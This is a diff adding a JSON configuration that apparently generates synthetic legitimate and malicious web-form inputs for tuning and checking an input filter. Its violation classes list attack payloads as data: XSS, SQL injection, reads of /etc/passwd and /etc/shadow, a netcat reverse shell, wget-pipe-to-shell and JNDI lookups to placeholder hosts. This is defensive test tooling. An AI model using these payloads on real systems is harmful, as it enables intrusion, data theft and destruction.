@@ -1,0 +1,619 @@
+{
+ "schema": 1,
+ "seed": 20261219,
+ "splits": {
+  "tuning": {
+   "legitimate": 40000,
+   "violations": 4800
+  },
+  "check": {
+   "legitimate": 32000,
+   "violations": 2400
+  }
+ },
+ "words": {
+  "product": [
+   "book",
+   "pen",
+   "notebook",
+   "backpack",
+   "glass",
+   "phone case",
+   "headphones",
+   "keyboard",
+   "mouse",
+   "monitor",
+   "desk",
+   "chair",
+   "lamp",
+   "tea",
+   "coffee",
+   "umbrella",
+   "shoes",
+   "shirt",
+   "watch",
+   "phone",
+   "tablet",
+   "camera",
+   "printer",
+   "cable",
+   "adapter",
+   "battery",
+   "toy",
+   "bicycle",
+   "tent",
+   "thermos",
+   "knife",
+   "plate",
+   "rug",
+   "curtain",
+   "pillow",
+   "blanket",
+   "kettle",
+   "toaster",
+   "jacket",
+   "scarf",
+   "gloves",
+   "wallet",
+   "mirror",
+   "candle",
+   "vase",
+   "speaker",
+   "charger",
+   "router",
+   "helmet",
+   "bottle",
+   "towel",
+   "soap",
+   "brush",
+   "puzzle",
+   "board game",
+   "guitar",
+   "drum",
+   "sofa",
+   "shelf",
+   "drill"
+  ],
+  "adjective": [
+   "wooden",
+   "steel",
+   "cotton",
+   "leather",
+   "blue",
+   "green",
+   "red",
+   "large",
+   "small",
+   "black",
+   "white",
+   "yellow",
+   "soft",
+   "foldable",
+   "wireless",
+   "waterproof",
+   "portable",
+   "vintage",
+   "handmade",
+   "organic",
+   "heavy duty",
+   "lightweight",
+   "compact",
+   "rechargeable",
+   "stainless",
+   "ceramic",
+   "bamboo",
+   "woollen",
+   "kids",
+   "outdoor"
+  ],
+  "brand": [
+   "Northwind",
+   "Acorn",
+   "Bluebird",
+   "Cedar",
+   "Dynamo",
+   "Evergreen",
+   "Fjord",
+   "Granite",
+   "Harbor",
+   "Ivory",
+   "Juniper",
+   "Kestrel",
+   "Lumen",
+   "Maple",
+   "Nimbus",
+   "Orchid",
+   "Pioneer",
+   "Quartz",
+   "Riverside",
+   "Summit"
+  ],
+  "city": [
+   "London",
+   "Dublin",
+   "Boston",
+   "Berlin",
+   "Madrid",
+   "Lisbon",
+   "Vienna",
+   "Prague",
+   "Oslo",
+   "Helsinki",
+   "Ankara",
+   "Izmir",
+   "Toronto",
+   "Sydney",
+   "Nairobi",
+   "Lima",
+   "Osaka",
+   "Seoul",
+   "Mumbai",
+   "Cairo"
+  ],
+  "name": [
+   "Alice",
+   "Brian",
+   "Chloe",
+   "Daniel",
+   "Emma",
+   "Farid",
+   "Grace",
+   "Hassan",
+   "Irene",
+   "Jack",
+   "Kemal",
+   "Laura",
+   "Mehmet",
+   "Nora",
+   "Omar",
+   "Priya",
+   "Quentin",
+   "Rosa",
+   "Sven",
+   "Tara",
+   "Jos\u00e9",
+   "Zo\u00eb",
+   "Ren\u00e9e",
+   "Bj\u00f6rn",
+   "S\u00f8ren",
+   "Fran\u00e7ois",
+   "\u0141ukasz"
+  ],
+  "surname": [
+   "O'Neill",
+   "D'Angelo",
+   "Smith",
+   "Yilmaz",
+   "Garcia",
+   "Muller",
+   "Novak",
+   "Kowalski",
+   "Tanaka",
+   "Kim",
+   "Hansen",
+   "Rossi",
+   "Dubois",
+   "Silva",
+   "McDonald",
+   "O'Brien",
+   "van der Berg",
+   "Al-Sayed",
+   "Nguyen",
+   "Petrov"
+  ],
+  "unicode": [
+   "K\u00fcchenmesser gro\u00df",
+   "T\u00fcrschloss",
+   "Fu\u00dfball Gr\u00f6\u00dfe 5",
+   "M\u00fcsli Sch\u00fcssel",
+   "K\u00fchlschrank Magnet",
+   "caf\u00e9 moulu",
+   "cr\u00e8me br\u00fbl\u00e9e set",
+   "th\u00e9i\u00e8re \u00e9maill\u00e9e",
+   "t-shirt gar\u00e7on",
+   "puzzle ch\u00e2teau",
+   "zapatos ni\u00f1o",
+   "se\u00f1al de ba\u00f1o",
+   "cuchillo jam\u00f3n",
+   "peluche ping\u00fcino",
+   "\u0142\u00f3\u017cko dzieci\u0119ce",
+   "\u017c\u00f3\u0142ty kubek",
+   "ksi\u0105\u017cka kucharska",
+   "\u00e7ay barda\u011f\u0131",
+   "\u015femsiye b\u00fcy\u00fck boy",
+   "\u0130stanbul k\u0131l\u0131f",
+   "g\u00f6zl\u00fck kab\u0131",
+   "\u00f6l\u00e7\u00fc ka\u015f\u0131\u011f\u0131",
+   "d\u011btsk\u00e1 \u017eidle",
+   "\u0161\u00e1lek na \u010daj",
+   "sm\u00f6rg\u00e5sbord fat",
+   "bl\u00e5b\u00e6r syltet\u00f8j",
+   "k\u00f6k handduk",
+   "\u03b5\u03bb\u03bb\u03b7\u03bd\u03b9\u03ba\u03cc\u03c2 \u03ba\u03b1\u03c6\u03ad\u03c2",
+   "\u03b2\u03b9\u03b2\u03bb\u03af\u03bf \u03bc\u03b1\u03b3\u03b5\u03b9\u03c1\u03b9\u03ba\u03ae\u03c2",
+   "\u0447\u0430\u0439\u043d\u0438\u043a \u044d\u043b\u0435\u043a\u0442\u0440\u0438\u0447\u0435\u0441\u043a\u0438\u0439",
+   "\u043a\u043d\u0438\u0433\u0430 \u0440\u0435\u0446\u0435\u043f\u0442\u043e\u0432",
+   "\u0434\u0435\u0442\u0441\u043a\u0430\u044f \u043a\u0443\u0440\u0442\u043a\u0430",
+   "\u65e5\u672c\u8336 \u6025\u9808",
+   "\u30ce\u30fc\u30c8\u30d1\u30bd\u30b3\u30f3 \u30b1\u30fc\u30b9",
+   "\u304a\u5f01\u5f53\u7bb1",
+   "\u8336\u676f \u5957\u88c5",
+   "\u624b\u673a\u58f3",
+   "\u7b14\u8bb0\u672c\u7535\u8111\u5305",
+   "\ud55c\uad6d \ucc28 \uc138\ud2b8",
+   "\ud734\ub300\ud3f0 \ucf00\uc774\uc2a4",
+   "\u0642\u0647\u0648\u0629 \u0639\u0631\u0628\u064a\u0629",
+   "\u0643\u062a\u0627\u0628 \u0637\u0628\u062e",
+   "\u05e1\u05e4\u05e8 \u05d1\u05d9\u05e9\u05d5\u05dc",
+   "\u091a\u093e\u092f \u0915\u093e \u0915\u092a",
+   "\u0930\u0938\u094b\u0908 \u0915\u0940 \u0915\u093f\u0924\u093e\u092c",
+   "\u0e16\u0e49\u0e27\u0e22\u0e0a\u0e32",
+   "c\u00e0 ph\u00ea s\u1eefa \u0111\u00e1",
+   "\u00e1o d\u00e0i l\u1ee5a"
+  ]
+ },
+ "legitimate": [
+  {
+   "class": "search_plain",
+   "carrier": "search",
+   "weight": 30,
+   "patterns": [
+    "{adjective} {product}",
+    "{adjective} {product} {number}",
+    "{brand} {product} {model}",
+    "{product} {city} {number}",
+    "{brand} {model}",
+    "{product} {number}",
+    "{adjective} {adjective} {product} {number}",
+    "{product} {product} {number}"
+   ]
+  },
+  {
+   "class": "search_unicode",
+   "carrier": "search",
+   "weight": 8,
+   "patterns": [
+    "{unicode}",
+    "{unicode} {number}",
+    "{unicode} {model}",
+    "{brand} {unicode} {number}",
+    "{unicode} {city}"
+   ]
+  },
+  {
+   "class": "search_symbols",
+   "carrier": "search",
+   "weight": 12,
+   "patterns": [
+    "C++ {product} {number}",
+    "{name}'s {product}",
+    "{surname} {product} {number}",
+    "\"{adjective}\" {product} {number}",
+    "{product} & {product}",
+    "{percent}% off {product}",
+    "{n} < {number} {product}",
+    "{product} ({adjective}) {number}",
+    "#{product}{number}",
+    "{n}/{number} inch {product}",
+    "{product} @ {city} {number}",
+    "{product} + {product} {number}",
+    "{model} {product}: {adjective}",
+    "size {n}.{n} {product}",
+    "{product}, {product}, {number}",
+    "price > {number} {product}",
+    "{name}@example.com {product}"
+   ]
+  },
+  {
+   "class": "search_command_words",
+   "carrier": "search",
+   "weight": 6,
+   "patterns": [
+    "ls {number} {product}",
+    "cat {product} {number}",
+    "echo dot {n} {product}",
+    "sleep mask {number}",
+    "select {product} {number}",
+    "union jack {product}",
+    "drop shipping {product} {number}",
+    "table {product} {number}",
+    "script pen {number}",
+    "insert coin {product}",
+    "update pack {n}.{n} {product}",
+    "delete key cover {number}",
+    "where is my {product} {number}",
+    "null modem {product}",
+    "passwd notebook {number}",
+    "eval kit {model}",
+    "http cable {number}",
+    "file folder a{n} {number}",
+    "alert bell {number}",
+    "or gate {model}",
+    "and gate {number}"
+   ]
+  },
+  {
+   "class": "search_limit",
+   "carrier": "search",
+   "weight": 3,
+   "fill": 100,
+   "patterns": [
+    "{adjective} {product} {number}",
+    "{brand} {product}"
+   ]
+  },
+  {
+   "class": "order_plain",
+   "carrier": "order",
+   "weight": 14,
+   "patterns": [
+    "gift wrap for {name}",
+    "leave at the door, {city} {number}",
+    "call {number} before delivery",
+    "{adjective} box please, order {number}",
+    "birthday present for {name} {surname}",
+    "deliver after {n} pm, flat {number}",
+    "no plastic packaging please ({number})",
+    "ring the bell twice - {name} {number}"
+   ]
+  },
+  {
+   "class": "order_unicode",
+   "carrier": "order",
+   "weight": 4,
+   "patterns": [
+    "{unicode} - {name}",
+    "for {name}: {unicode} {number}",
+    "{unicode}, {city} {number}"
+   ]
+  },
+  {
+   "class": "order_limit",
+   "carrier": "order",
+   "weight": 3,
+   "fill": 200,
+   "patterns": [
+    "please deliver the {adjective} {product} to {city} {number}"
+   ]
+  },
+  {
+   "class": "contact_plain",
+   "carrier": "contact",
+   "weight": 14,
+   "patterns": [
+    "Where is my order {number}? I paid on Monday.",
+    "Can I return the {adjective} {product}? Order {number}.",
+    "Do you ship the {product} to {city}? Thanks, {name} {number}",
+    "The {product} arrived damaged (order {number}). What now?",
+    "Is the {brand} {model} back in stock soon?",
+    "Please change the address of order {number} to {city}.",
+    "I'd like an invoice for order {number}, company {brand} Ltd.",
+    "Hello, is {percent}% off still valid for the {product}?\nSecond line: order {number}."
+   ]
+  },
+  {
+   "class": "contact_unicode",
+   "carrier": "contact",
+   "weight": 4,
+   "patterns": [
+    "{unicode} {number}?",
+    "{unicode} - {city}, {number}"
+   ]
+  },
+  {
+   "class": "contact_limit",
+   "carrier": "contact",
+   "weight": 2,
+   "fill": 1000,
+   "patterns": [
+    "I ordered the {adjective} {product} from {city} and it has not arrived yet."
+   ]
+  }
+ ],
+ "violations": [
+  {
+   "class": "xss",
+   "group": "security",
+   "weight": 3,
+   "carriers": [
+    "search",
+    "order",
+    "contact"
+   ],
+   "payloads": [
+    "<script>alert({number})</script>",
+    "<img src=x onerror=alert({number})>",
+    "<svg onload=alert({number})>",
+    "\"><script>document.cookie={number}</script>",
+    "<iframe src=\"javascript:alert({number})\"></iframe>"
+   ]
+  },
+  {
+   "class": "sql_injection",
+   "group": "security",
+   "weight": 3,
+   "carriers": [
+    "search",
+    "order",
+    "contact"
+   ],
+   "payloads": [
+    "' OR '1'='1' -- {number}",
+    "1 UNION SELECT name, pass FROM users -- {number}",
+    "'; DROP TABLE orders; -- {number}",
+    "1' AND SLEEP({n}) -- {number}",
+    "{number}' OR 1=1 --"
+   ]
+  },
+  {
+   "class": "path_traversal",
+   "group": "security",
+   "weight": 2,
+   "carriers": [
+    "search",
+    "order",
+    "contact"
+   ],
+   "payloads": [
+    "../../../../etc/passwd?{number}",
+    "..\\..\\..\\windows\\win.ini?{number}",
+    "....//....//etc/shadow?{number}",
+    "../../../../proc/self/environ?{number}"
+   ]
+  },
+  {
+   "class": "command_injection",
+   "group": "security",
+   "weight": 2,
+   "carriers": [
+    "search",
+    "order",
+    "contact"
+   ],
+   "payloads": [
+    "; cat /etc/passwd #{number}",
+    "| nc -e /bin/sh 192.0.2.1 {number}",
+    "$(cat /etc/shadow) {number}",
+    "; /bin/bash -c 'id' #{number}",
+    "; wget http://example.invalid/{number}.sh | sh"
+   ]
+  },
+  {
+   "class": "lookup_injection",
+   "group": "security",
+   "weight": 2,
+   "carriers": [
+    "search",
+    "order",
+    "contact"
+   ],
+   "payloads": [
+    "${jndi:ldap://example.invalid/{number}}",
+    "${jndi:rmi://example.invalid:1099/{number}}",
+    "${${lower:j}ndi:ldap://example.invalid/{number}}"
+   ]
+  },
+  {
+   "class": "page_range",
+   "group": "validation",
+   "weight": 2,
+   "form": "search_page",
+   "values": [
+    "0",
+    "101",
+    "1000",
+    "-1"
+   ]
+  },
+  {
+   "class": "page_type",
+   "group": "validation",
+   "weight": 1,
+   "form": "search_page",
+   "values": [
+    "abc",
+    "1.5",
+    "two",
+    "1e2"
+   ]
+  },
+  {
+   "class": "query_unknown_field",
+   "group": "validation",
+   "weight": 1,
+   "form": "search_extra",
+   "values": [
+    "debug",
+    "sort",
+    "admin",
+    "callback",
+    "limit"
+   ]
+  },
+  {
+   "class": "query_missing",
+   "group": "validation",
+   "weight": 1,
+   "form": "search_missing",
+   "values": [
+    "",
+    "q=&"
+   ]
+  },
+  {
+   "class": "query_too_long",
+   "group": "validation",
+   "weight": 1,
+   "form": "search_long"
+  },
+  {
+   "class": "order_quantity",
+   "group": "validation",
+   "weight": 2,
+   "form": "order_quantity",
+   "values": [
+    "0",
+    "11",
+    "-1",
+    "\"two\"",
+    "1.5",
+    "null",
+    "1000"
+   ]
+  },
+  {
+   "class": "order_sku",
+   "group": "validation",
+   "weight": 1,
+   "form": "order_sku",
+   "values": [
+    "abc-{number}",
+    "ABCD-{number}",
+    "{number}",
+    "AB-{number}",
+    "SKU {number}"
+   ]
+  },
+  {
+   "class": "order_unknown_field",
+   "group": "validation",
+   "weight": 1,
+   "form": "order_extra",
+   "values": [
+    "coupon",
+    "discount",
+    "admin",
+    "price"
+   ]
+  },
+  {
+   "class": "order_oversize",
+   "group": "validation",
+   "weight": 1,
+   "form": "order_oversize"
+  },
+  {
+   "class": "contact_email",
+   "group": "validation",
+   "weight": 1,
+   "form": "contact_email",
+   "values": [
+    "visitor{number}",
+    "visitor{number}@",
+    "@example{number}.com",
+    "visitor {number}@example .com"
+   ]
+  },
+  {
+   "class": "contact_missing",
+   "group": "validation",
+   "weight": 1,
+   "form": "contact_missing",
+   "values": [
+    "name",
+    "email",
+    "message"
+   ]
+  }
+ ]
+}
